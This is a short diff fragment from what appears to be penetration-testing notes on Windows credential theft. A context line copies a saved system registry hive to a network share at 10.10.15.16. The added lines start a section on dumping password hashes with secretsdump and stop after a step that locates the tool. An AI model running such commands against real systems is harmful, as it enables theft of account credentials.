@@ -46,3 +46,10 @@ C:\> move system.save \\10.10.15.16\CompData
 ---
 
 ## Hash dumping with `secretsdump`
+
+#### 1) Find `secretsdump`
+```bash
+locate secretsdump
+```
+
+#### 2) 
